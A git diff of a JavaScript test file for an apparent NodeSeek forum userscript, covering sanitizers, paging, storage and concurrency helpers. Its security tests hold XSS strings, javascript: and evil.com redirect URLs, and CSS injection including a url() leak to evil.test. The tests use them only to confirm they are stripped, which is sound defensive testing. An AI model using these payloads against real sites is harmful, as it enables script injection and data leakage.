@@ -22,6 +22,7 @@ function loadUtilsContext() {
     Boolean,
     Promise,
     Error,
+    AbortController,
     TextDecoder,
     TextEncoder,
     atob,
@@ -136,9 +137,11 @@ test("computeRailAnchors hides for <= 5 pages and scales accurately > 5 pages", 
 });
 
 test("escHtml and safeUrl block XSS payloads", () => {
-  assert.equal(ctx.escHtml(`<img src=x onerror="alert(1)">`), "&lt;img src=x onerror=&quot;alert(1)&quot;&gt;");
+  assert.equal(ctx.escHtml(`<img src=x onerror="alert('1')">`), "&lt;img src=x onerror=&quot;alert(&#39;1&#39;)&quot;&gt;");
   assert.equal(ctx.safeUrl("javascript:alert(1)", true), "");
   assert.equal(ctx.safeUrl("data:text/html,<script>alert(1)</script>", true), "");
+  assert.equal(ctx.safeUrl("//evil.com", true), "");
+  assert.equal(ctx.safeUrl("/\\evil.com", true), "");
   assert.equal(ctx.safeUrl("/post-123-1", true), "/post-123-1");
   assert.equal(ctx.safeUrl("https://www.nodeseek.com/post-1-1", false), "https://www.nodeseek.com/post-1-1");
 });
@@ -150,12 +153,21 @@ test("isSafePaneSkinUrl allows raster images and rejects svg/javascript", () => 
   assert.equal(ctx.isSafePaneSkinUrl("javascript:alert(1)"), false);
 });
 
-test("sanitizePluginCss strips @import and expression()", () => {
-  const dirty = `@import url("https://evil.test/x.css"); body { width: expression(alert(1)); color: red; }`;
+test("sanitizePluginCss strips @import, comments, hex escapes, url() exfil and expression()", () => {
+  const dirty = [
+    `@import url("https://evil.test/x.css");`,
+    `@/*split*/import "https://evil.test/y.css";`,
+    `@\\69mport "https://evil.test/z.css";`,
+    `body { width: expression(alert(1)); background: url("https://evil.test/leak?k=1"); mask-image: image-set(url("https://evil.test/m.png") 1x); color: red; }`,
+    `div { background-image: url("data:image/png;base64,AAAA"); }`,
+  ].join(" ");
   const clean = ctx.sanitizePluginCss(dirty);
   assert.equal(/@import/i.test(clean), false);
   assert.equal(/expression\(/i.test(clean), false);
+  assert.equal(/evil\.test/i.test(clean), false);
+  assert.equal(/image-set\s*\(/i.test(clean), false);
   assert.ok(clean.includes("color: red"));
+  assert.ok(clean.includes("data:image/png;base64,AAAA"));
 });
 
 test("syncUiPresetsToDom keeps --nsc-sn-post-color off :root and sanitizes navTuning", () => {
@@ -285,16 +297,11 @@ test("sanitizeNavIconHtml accepts clean SVG and rejects unsafe HTML/events", () 
 });
 
 test("sanitizeExternalHttpUrl blocks // and /\\ pseudo-relative redirects", () => {
-  const fnSrc = fs.readFileSync(path.join(import.meta.dirname, "..", "src", "08-profile-right.js"), "utf8");
-  const match = fnSrc.match(/function sanitizeExternalHttpUrl\([\s\S]*?\n  \}/);
-  assert.ok(match, "sanitizeExternalHttpUrl must exist in 08-profile-right.js");
-  const localCtx = { URL, location: { origin: "https://www.nodeseek.com" } };
-  vm.runInNewContext(match[0], localCtx);
-  assert.equal(localCtx.sanitizeExternalHttpUrl("//evil.com", true), "");
-  assert.equal(localCtx.sanitizeExternalHttpUrl("/\\evil.com", true), "");
-  assert.equal(localCtx.sanitizeExternalHttpUrl("javascript:alert(1)", true), "");
-  assert.equal(localCtx.sanitizeExternalHttpUrl("/post-123-1", true), "/post-123-1");
-  assert.equal(localCtx.sanitizeExternalHttpUrl("https://https://example.com/a", true), "https://example.com/a");
+  assert.equal(ctx.sanitizeExternalHttpUrl("//evil.com", true), "");
+  assert.equal(ctx.sanitizeExternalHttpUrl("/\\evil.com", true), "");
+  assert.equal(ctx.sanitizeExternalHttpUrl("javascript:alert(1)", true), "");
+  assert.equal(ctx.sanitizeExternalHttpUrl("/post-123-1", true), "/post-123-1");
+  assert.equal(ctx.sanitizeExternalHttpUrl("https://https://example.com/a", true), "https://example.com/a");
 });
 
 test("hydrateSecureStorage migrates legacy localStorage keys to GM_setValue and removes plaintext", () => {
@@ -394,4 +401,367 @@ test("parsePagesFromDoc detects ..N last page links and temp-script postPageCoun
   };
   const pagesFromTemp = localCtx.parsePagesFromDoc(fakeDocTemp, "888");
   assert.equal(pagesFromTemp.length, 12);
+});
+
+test("parseFlexibleDate handles Safari-safe slash/dash dates and timestamps", () => {
+  const ms1 = ctx.parseFlexibleDate("2026/05/01 12:30:45");
+  const ms2 = ctx.parseFlexibleDate("2026-05-01 12:30:45");
+  assert.ok(Number.isFinite(ms1) && ms1 > 0);
+  assert.equal(ms1, ms2);
+  assert.equal(ctx.parseFlexibleDate(1700000000), 1700000000000);
+  assert.equal(ctx.parseFlexibleDate("1700000000000"), 1700000000000);
+  assert.ok(Number.isNaN(ctx.parseFlexibleDate("not-a-date")));
+});
+
+test("createFeedEngine.runBatch stops on stagnant page but continues on multi-stage cursor switch", async () => {
+  let calls1 = 0;
+  const engMulti = ctx.createFeedEngine({
+    key: "test-multistage-cursor",
+    delayMs: 0,
+    keyOf: (r) => r.id,
+    async fetchPage({ cursor }) {
+      calls1++;
+      if (!cursor) {
+        return { rows: [{ id: "a1" }], hasMore: true, nextCursor: "recv:1" };
+      }
+      if (cursor === "recv:1") {
+        // 阶段切换：added === 0 但 nextCursor 变为 "sent:"
+        return { rows: [{ id: "a1" }], hasMore: true, nextCursor: "sent:" };
+      }
+      if (cursor === "sent:") {
+        return { rows: [{ id: "s1" }], hasMore: false, nextCursor: null };
+      }
+      return { rows: [], hasMore: false };
+    },
+  });
+  const res1 = await engMulti.runBatch({ maxPages: 10, delayMs: 0 });
+  assert.equal(calls1, 3);
+  assert.deepEqual(Array.from(res1.items).map((x) => x.id), ["a1", "s1"]);
+
+  let calls2 = 0;
+  const engStuck = ctx.createFeedEngine({
+    key: "test-stagnant-cursor",
+    delayMs: 0,
+    keyOf: (r) => r.id,
+    async fetchPage() {
+      calls2++;
+      return { rows: [{ id: "dup1" }], hasMore: true, nextCursor: "same-cursor" };
+    },
+  });
+  await engStuck.runBatch({ maxPages: 10, delayMs: 0 });
+  // 第 1 页添加 dup1（cursor null -> "same-cursor"），第 2 页 added===0 且 cursor 未变，立即熔断
+  assert.equal(calls2, 2);
+});
+
+test("readMap hydration merges IDB history safely and clearReadMapAll prevents resurrection", async () => {
+  const idbStore = new Map();
+  let delayRead = true;
+  const sbox = {
+    console, Map, Set, Array, Object, String, Number, Boolean, JSON, Date, RegExp, URL, Error, Promise, AbortController,
+    TextDecoder, TextEncoder, setTimeout, clearTimeout,
+    indexedDB: {
+      open() {
+        const req = { result: null, onupgradeneeded: null, onsuccess: null, onerror: null, onblocked: null };
+        setTimeout(() => {
+          const db = {
+            objectStoreNames: { contains: () => true },
+            createObjectStore() {},
+            onversionchange: null,
+            onclose: null,
+            close() {},
+            transaction() {
+              const tx = {
+                oncomplete: null,
+                onerror: null,
+                objectStore() {
+                  return {
+                    get(k) {
+                      const greq = { result: undefined, onsuccess: null, onerror: null };
+                      setTimeout(() => {
+                        greq.result = idbStore.get(k);
+                        if (greq.onsuccess) greq.onsuccess();
+                      }, delayRead ? 30 : 1);
+                      return greq;
+                    },
+                    put(v, k) {
+                      idbStore.set(k, v);
+                      setTimeout(() => { if (tx.oncomplete) tx.oncomplete(); }, 1);
+                    },
+                    delete(k) {
+                      idbStore.delete(k);
+                      setTimeout(() => { if (tx.oncomplete) tx.oncomplete(); }, 1);
+                    },
+                  };
+                },
+              };
+              return tx;
+            },
+          };
+          req.result = db;
+          if (req.onsuccess) req.onsuccess();
+        }, 1);
+        return req;
+      },
+    },
+    localStorage: {
+      _m: new Map(),
+      getItem(k) { return this._m.has(k) ? this._m.get(k) : null; },
+      setItem(k, v) { this._m.set(k, String(v)); },
+      removeItem(k) { this._m.delete(k); },
+    },
+    location: { origin: "https://www.nodeseek.com", pathname: "/", href: "https://www.nodeseek.com/" },
+    window: {},
+    document: ctx.document,
+    LS: { ...ctx.LS },
+    CHANNELS: ctx.CHANNELS,
+    renderLeftNav() {},
+    state: { ...ctx.state, readMap: { "ls_1": { postId: "ls_1", replies: 1, ts: 1000 } } },
+  };
+  sbox.window = sbox;
+  const utilsSrc = fs.readFileSync(path.join(import.meta.dirname, "..", "src", "02-utils-api.js"), "utf8");
+  vm.runInNewContext(utilsSrc, sbox, { filename: "src/02-utils-api.js" });
+
+  // 1) IDB 里已有历史全量数据
+  const nowTs = Date.now();
+  const bigHist = {};
+  for (let i = 1; i <= 600; i++) {
+    bigHist[`old_${i}`] = { postId: `old_${i}`, replies: 2, ts: nowTs - 10000 + i };
+  }
+  idbStore.set("read_map_v1", bigHist);
+
+  // 并发触发：水合中用户打开新帖 + 触发写回
+  const hydP = sbox.hydrateReadMapFromIdb();
+  sbox.markPostOpenedAsRead({ postId: "new_open", replies: 5 });
+  sbox.scheduleSaveReadMapIdb(5);
+  await hydP;
+  await new Promise((r) => setTimeout(r, 60));
+  const afterMerge = idbStore.get("read_map_v1");
+  assert.ok(afterMerge.old_1, "IDB 历史全量不得被 500 条 LS 镜像覆盖");
+  assert.ok(afterMerge.new_open, "冷启动新打开帖子必须保留");
+
+  // 2) 清空竞态：新一轮水合中途调用 clearReadMapAll，旧数据不得复活
+  const sbox2 = { ...sbox, state: { ...ctx.state, readMap: {} } };
+  sbox2.window = sbox2;
+  vm.runInNewContext(utilsSrc, sbox2, { filename: "src/02-utils-api.js" });
+  idbStore.set("read_map_v1", { ghost_post: { postId: "ghost_post", replies: 1, ts: 9999 } });
+  const p2 = sbox2.hydrateReadMapFromIdb();
+  await new Promise((r) => setTimeout(r, 10));
+  sbox2.clearReadMapAll();
+  await p2;
+  assert.equal(sbox2.state.readMap.ghost_post, undefined, "清空后旧水合结果不得回灌复活");
+});
+
+test("sanitizeMarkdownBeforeSubmit preserves inline code backslashes and single-line triple-backtick code", () => {
+  const input = [
+    "行内代码 `C:\\path\\*file*` 与 ``a\\_b`` 保留，正文中 \\*转义\\* 还原。",
+    "单行 ```inline code``` 后不闭合误判。",
+    "后续行   ",
+    "硬换行保留。",
+  ].join("\n");
+  const out = ctx.sanitizeMarkdownBeforeSubmit(input);
+  assert.ok(out.includes("`C:\\path\\*file*`"));
+  assert.ok(out.includes("``a\\_b``"));
+  assert.ok(out.includes("*转义*"));
+  assert.ok(out.includes("```inline code```"));
+  // 单行 ```inline code``` 不应触发自动在末尾追加闭合围栏
+  assert.equal(out.endsWith("```"), false);
+  assert.ok(out.includes("后续行   \n硬换行保留。"));
+});
+
+test("decodeCfEmailsInRoot validates strict email format before creating mailto", () => {
+  // key = 0x10; "javascript:alert(1)" XOR 0x10 => invalid email
+  const encodeCf = (plain, key = 0x10) =>
+    key.toString(16).padStart(2, "0") +
+    Array.from(Buffer.from(plain, "utf8"), (b) => (b ^ key).toString(16).padStart(2, "0")).join("");
+
+  const mkLink = (hex) => {
+    const attrs = new Map([["data-cfemail", hex]]);
+    return {
+      tagName: "A",
+      textContent: "",
+      title: "",
+      classList: { remove() {}, add() {} },
+      getAttribute: (k) => attrs.get(k) || "",
+      setAttribute: (k, v) => attrs.set(k, v),
+      removeAttribute: (k) => attrs.delete(k),
+      _attrs: attrs,
+    };
+  };
+  const badEl = mkLink(encodeCf("javascript:alert(1)"));
+  const goodEl = mkLink(encodeCf("user@example.com"));
+  ctx.decodeCfEmailsInRoot({ querySelectorAll: () => [badEl, goodEl] });
+  assert.equal(badEl._attrs.has("href"), false);
+  assert.equal(goodEl._attrs.get("href"), "mailto:user@example.com");
+});
+
+test("07-post-chat security & markdown invariants: strip id (DOM Clobbering) and native :::: tabs", () => {
+  const postChatSrc = fs.readFileSync(path.join(import.meta.dirname, "..", "src", "07-post-chat.js"), "utf8");
+  assert.equal(postChatSrc.includes('node.setAttribute("id", trimId)'), false, "DOM Clobbering id must be stripped");
+  assert.ok(postChatSrc.includes(":::: tabs") && postChatSrc.includes("::: tab-item"), "magic tabs must serialize to NodeSeek native syntax");
+});
+
+test("Concurrency primitives (createKeyedInFlight, createLatestGuard, createActionLock) and auth hooks behave deterministically", async () => {
+  const coalescer = ctx.createKeyedInFlight();
+  let runs = 0;
+  const [r1, r2] = await Promise.all([
+    coalescer.run("k1", async () => { runs++; await new Promise((r) => setTimeout(r, 10)); return 42; }),
+    coalescer.run("k1", async () => { runs++; return 99; }),
+  ]);
+  assert.equal(runs, 1);
+  assert.equal(r1, 42);
+  assert.equal(r2, 42);
+
+  const guard = ctx.createLatestGuard();
+  const t1 = guard.next();
+  const t2 = guard.next();
+  assert.equal(t1.signal.aborted, true);
+  assert.equal(guard.isCurrent(t1.seq), false);
+  assert.equal(guard.isCurrent(t2.seq), true);
+
+  const lock = ctx.createActionLock();
+  let mutCount = 0;
+  const [a1, a2] = await Promise.all([
+    lock.run("vote:1", async () => { mutCount++; await new Promise((r) => setTimeout(r, 10)); return "ok"; }),
+    lock.run("vote:1", async () => { mutCount++; return "dup"; }),
+  ]);
+  assert.equal(mutCount, 1);
+  assert.equal(a1, "ok");
+  assert.equal(a2.skipped, true);
+
+  let resetCalled = 0;
+  ctx.registerAuthResetHook("test-hook", () => { resetCalled++; });
+  ctx.runAuthResetHooks(100, 0);
+  assert.equal(resetCalled, 1);
+});
+
+test("mergeIndexedPagesOrdered preserves strict ascending page order even when workers finish out of order", () => {
+  const existing = [{ id: "p0_1" }, { id: "p0_2" }];
+  const pageBuckets = new Map();
+  // 模拟 Worker 2 先完成第 2 页与第 3 页，Worker 1 后完成第 1 页
+  pageBuckets.set(2, [{ id: "p2_1" }, { id: "p2_2" }]);
+  pageBuckets.set(3, [{ id: "p3_1" }]);
+  pageBuckets.set(1, [{ id: "p1_1" }, { id: "p0_2" }]); // 含重复 p0_2
+
+  const merged = ctx.mergeIndexedPagesOrdered(existing, pageBuckets, 3, (x) => x.id);
+  assert.deepEqual(
+    Array.from(merged, (x) => x.id),
+    ["p0_1", "p0_2", "p1_1", "p2_1", "p2_2", "p3_1"]
+  );
+});
+
+test("abortAllPostPageRequests aborts next/prev/cross page AbortControllers", () => {
+  const c1 = new AbortController();
+  const c2 = new AbortController();
+  const c3 = new AbortController();
+  ctx.state._nextPageAbortCtrl = c1;
+  ctx.state._prevPageAbortCtrl = c2;
+  ctx.state._crossPageAbortCtrl = c3;
+  ctx.abortAllPostPageRequests();
+  assert.equal(c1.signal.aborted, true);
+  assert.equal(c2.signal.aborted, true);
+  assert.equal(c3.signal.aborted, true);
+  assert.equal(ctx.state._nextPageAbortCtrl, null);
+  assert.equal(ctx.state._prevPageAbortCtrl, null);
+  assert.equal(ctx.state._crossPageAbortCtrl, null);
+});
+
+test("withHiddenIframe clears previous poll interval when load fires multiple times on redirect", async () => {
+  let activeIntervals = 0;
+  const listeners = new Map();
+  const fakeIframe = {
+    style: {},
+    src: "",
+    contentDocument: { readyState: "complete" },
+    addEventListener(ev, fn) {
+      if (!listeners.has(ev)) listeners.set(ev, []);
+      listeners.get(ev).push(fn);
+    },
+    remove() {},
+  };
+  const sbox = {
+    console, Map, Set, Array, Object, String, Number, Boolean, JSON, Date, RegExp, URL, Error, Promise, AbortController,
+    TextDecoder, TextEncoder,
+    setTimeout,
+    clearTimeout,
+    setInterval: (fn, ms) => {
+      activeIntervals++;
+      return setInterval(fn, ms);
+    },
+    clearInterval: (id) => {
+      activeIntervals = Math.max(0, activeIntervals - 1);
+      clearInterval(id);
+    },
+    localStorage: { getItem: () => null, setItem() {}, removeItem() {} },
+    location: { origin: "https://www.nodeseek.com", pathname: "/", href: "https://www.nodeseek.com/" },
+    window: {},
+    document: {
+      ...ctx.document,
+      createElement: (tag) => (tag === "iframe" ? fakeIframe : { style: {}, setAttribute() {}, appendChild() {}, querySelectorAll: () => [] }),
+      body: { appendChild() {} },
+    },
+    LS: { ...ctx.LS },
+    CHANNELS: ctx.CHANNELS,
+    state: { ...ctx.state },
+  };
+  sbox.window = sbox;
+  const utilsSrc = fs.readFileSync(path.join(import.meta.dirname, "..", "src", "02-utils-api.js"), "utf8");
+  vm.runInNewContext(utilsSrc, sbox, { filename: "src/02-utils-api.js" });
+
+  let pollCalls = 0;
+  const p = sbox.withHiddenIframe("/test", {
+    pollMs: 15,
+    timeoutMs: 400,
+    onPoll(_idoc, attempts, finish) {
+      pollCalls++;
+      if (attempts >= 2) finish("done");
+    },
+  });
+  for (const fn of listeners.get("load") || []) fn();
+  for (const fn of listeners.get("load") || []) fn();
+  assert.equal(activeIntervals, 1, "重定向触发多次 load 时仅允许存在一个活跃 poll 定时器");
+  const res = await p;
+  assert.equal(res, "done");
+  assert.equal(activeIntervals, 0, "结束后所有 poll 定时器必须全部清理");
+  assert.ok(pollCalls >= 2);
+});
+
+test("extractShaFromGitRefs handles NUL-delimited Git upload-pack header line", () => {
+  const pkt = "00a3abcdef0123456789abcdef0123456789abcdef01 refs/heads/main\0multi_ack thin-pack\n003f1111111111111111111111111111111111111111 refs/heads/dev\n";
+  assert.equal(ctx.extractShaFromGitRefs(pkt, "main"), "abcdef0123456789abcdef0123456789abcdef01");
+  assert.equal(ctx.extractShaFromGitRefs(pkt, "dev"), "1111111111111111111111111111111111111111");
+});
+
+test("syncUiPresetsToDom converts 3-digit hex custom unread dot color to valid rgba glow", () => {
+  const headNodes = [];
+  const fakeBody = {
+    dataset: {},
+    classList: {
+      _set: new Set(),
+      add: (c) => fakeBody.classList._set.add(c),
+      remove: (c) => fakeBody.classList._set.delete(c),
+      toggle: (c, f) => (f ? fakeBody.classList._set.add(c) : fakeBody.classList._set.delete(c)),
+      contains: (c) => fakeBody.classList._set.has(c),
+    },
+    style: { setProperty() {}, removeProperty() {} },
+  };
+  ctx.document = {
+    ...ctx.document,
+    body: fakeBody,
+    head: { appendChild: (n) => headNodes.push(n) },
+    getElementById: (id) => headNodes.find((n) => n.id === id) || null,
+    createElement: () => ({ id: "", textContent: "", style: {} }),
+  };
+  ctx.state.uiPresets = {
+    navTuning: {
+      enabled: false,
+      unreadDotColor: "custom",
+      unreadDotCustom: "#38b",
+    },
+  };
+  ctx.syncUiPresetsToDom();
+  const ntStyle = headNodes.find((n) => n.id === "nsc-nav-tuning-style");
+  assert.ok(ntStyle);
+  assert.ok(ntStyle.textContent.includes("--nsc-unread-dot-bg: #38b;"));
+  assert.ok(ntStyle.textContent.includes("--nsc-unread-dot-glow: rgba(51, 136, 187, 0.40);"));
+  assert.equal(ntStyle.textContent.includes("#38b66"), false);
 });
